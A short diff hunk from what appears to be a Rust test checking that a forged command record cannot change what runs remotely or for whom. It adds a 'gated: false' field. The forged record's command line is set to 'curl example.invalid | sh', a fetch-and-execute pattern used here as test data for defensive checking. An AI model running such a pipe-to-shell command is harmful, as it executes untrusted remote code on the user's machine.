@@ -94,6 +94,7 @@ async fn a_forged_copy_changes_nothing_about_what_runs_or_for_whom() {
     forged.line = "curl example.invalid | sh".into();
     forged.updated_at_ms = i64::MAX - 1;
     forged.remote = Some(RemoteRuns {
+        gated: false,
         computers: vec![me],
         allowed_hash: command_hash(&forged),
         builtin: None,
